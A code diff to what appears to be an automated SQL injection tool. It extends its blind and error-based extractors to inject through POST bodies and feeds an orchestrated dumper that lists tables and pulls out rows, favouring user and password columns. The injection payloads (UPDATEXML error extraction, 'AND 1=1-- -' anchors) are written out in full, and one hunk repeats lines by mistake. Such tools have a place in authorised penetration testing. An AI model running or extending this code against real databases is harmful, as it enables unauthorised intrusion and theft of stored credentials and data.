@@ -17,10 +17,20 @@ class BaseExtractor(ABC):
     def __init__(self, parsed_url: dict, send_fn, method: str, original_value: str, parameter_name: str, signature_payload: str):
         self.parsed_url = parsed_url
         self.send_fn = send_fn
-        self.method = method
+        self.method = method.upper()
         self.original_value = original_value
         self.parameter_name = parameter_name
         self.signature_payload = signature_payload
+        
+        # Recover context data automatically from send_fn
+        self.context_data = None
+        if hasattr(send_fn, '__self__') and hasattr(send_fn.__self__, 'data'):
+            self.context_data = send_fn.__self__.data
+
+    def _replace_data_parameter(self, parameter_name: str, new_value: str) -> list[tuple[str, str]]:
+        """Helper to swap a parameter value inside a POST body parameter tuple list."""
+        data_list = self.context_data or []
+        return [(k, new_value) if k == parameter_name else (k, v) for k, v in data_list]
 
     @abstractmethod
     def extract_data(self, sql_query: str) -> str:
@@ -46,10 +56,16 @@ class BlindExtractor(BaseExtractor):
 
     def _execute_probe(self, condition_string: str) -> bool:
         payload = self.template.format(value=self.original_value, condition=condition_string)
-        probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
+        
+        if self.method == "POST":
+            probe_request = self.parsed_url
+            probe_data = self._replace_data_parameter(self.parameter_name, payload)
+        else:
+            probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
+            probe_data = None
         
         try:
-            res = self.send_fn(probe_request, self.method)
+            res = self.send_fn(probe_request, method=self.method, data=probe_data)
             res_fp = FingerPrint(res, original_value=self.original_value, injected_payload=payload)
             
             if self.baseline_fp is None:
@@ -111,7 +127,6 @@ class BlindExtractor(BaseExtractor):
         return extracted_str
 
 
-
 class ErrorExtractor(BaseExtractor):
     """Handles data exfiltration over Error-based SQL injection using updatexml extraction filters."""
     
@@ -134,10 +149,15 @@ class ErrorExtractor(BaseExtractor):
         comment = " -- "
         payload = f"{self.original_value}{self.boundary} AND UPDATEXML(1, CONCAT(':', ({sql_query})), 1){comment}"
         
-        probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
+        if self.method == "POST":
+            probe_request = self.parsed_url
+            probe_data = self._replace_data_parameter(self.parameter_name, payload)
+        else:
+            probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
+            probe_data = None
         
         try:
-            res = self.send_fn(probe_request, self.method)
+            res = self.send_fn(probe_request, method=self.method, data=probe_data)
             response_text = getattr(res, "text", "") or getattr(res, "body", "") or str(res)
             
             for pattern in self.ERROR_PATTERNS:
@@ -193,7 +213,6 @@ class OrchestratedDumper:
             tables.append(table_name)
             table_row += 1
 
-
         for table in tables:
             if table.lower() in ["information_schema", "performance_schema", "mysql", "sys"]:
                 continue
@@ -219,6 +238,8 @@ class OrchestratedDumper:
             print(f"[*] Phase 4: Dumping data entries out of '{table}'...")
             output_buffer.append("Data Entries:")
             
+            target_cols = list(columns)
+            output_buffer.append("Data Entries:")
             target_cols = list(columns)
             if "user" in target_cols and "password" in target_cols:
                 target_cols = ["user", "password"]
@@ -254,17 +275,30 @@ class OrchestratedDumper:
                     
         return "\n".join(output_buffer)
 
-def run_extractor(target_url: dict, parameter_name: str, method: str, send_fn, finding) -> str:
+
+def run_extractor(target_url: dict, parameter_name: str, method: str, send_fn: Callable, finding) -> str:
     """Polymorphic factory endpoint entry point with absolute dynamic baseline calculations."""
     try:
-        query_list = target_url.get("query", [])
-        original_value = next((val for key, val in query_list if key == parameter_name), "") or ""
+        method = method.upper()
+        
+        # Dynamically recover context data parameters directly out of the runner object
+        context_data = None
+        if hasattr(send_fn, 'self') and hasattr(send_fn.self, 'data'):
+            context_data = send_fn.self.data
+        elif hasattr(send_fn, '__self__') and hasattr(send_fn.__self__, 'data'):
+            context_data = send_fn.__self__.data
+
+        if method == "POST" and context_data:
+            original_value = next((val for key, val in context_data if key == parameter_name), "") or ""
+        else:
+            query_list = target_url.get("query", [])
+            original_value = next((val for key, val in query_list if key == parameter_name), "") or ""
         
         if finding.technique_name == "boolean":
             if finding.evidence and finding.evidence.true_vs_baseline:
                 baseline_fp = finding.evidence.true_vs_baseline.baseline_fp
             else:
-                baseline_res = send_fn(target_url, method) 
+                baseline_res = send_fn(target_url, method=method, data=context_data)
                 baseline_fp = FingerPrint(baseline_res, original_value=original_value, injected_payload="")
             
             extractor_strategy = BlindExtractor(
@@ -301,12 +335,18 @@ def run_extractor(target_url: dict, parameter_name: str, method: str, send_fn, f
                 boundary = "'" if "'" in winning_payload else '"' if '"' in winning_payload else ""
                 true_anchor_payload = f"{original_value}{boundary} AND 1=1-- -"
                 
-                builder_url = replace_parameter(target_url, parameter_name, true_anchor_payload)
-                baseline_res = send_fn(builder_url, method)
+                if method == "POST":
+                    builder_url = target_url
+                    builder_data = [(k, true_anchor_payload) if k == parameter_name else (k, v) for k, v in (context_data or [])]
+                else:
+                    builder_url = replace_parameter(target_url, parameter_name, true_anchor_payload)
+                    builder_data = None
+                
+                baseline_res = send_fn(builder_url, method=method, data=builder_data)
                 
                 baseline_fp = FingerPrint(
-                    baseline_res, 
-                    original_value=original_value, 
+                    baseline_res,
+                    original_value=original_value,
                     injected_payload=true_anchor_payload
                 )
                 
@@ -325,7 +365,7 @@ def run_extractor(target_url: dict, parameter_name: str, method: str, send_fn, f
             
         dumper = OrchestratedDumper(extractor=extractor_strategy, parameter_name=parameter_name)
         return dumper.run()
-
+        
     except Exception as e:
         logger.exception("Extraction failure tracking error boundary state exception.")
         print(f"[!] Error building active polymorphic extraction pipeline context: {e}")
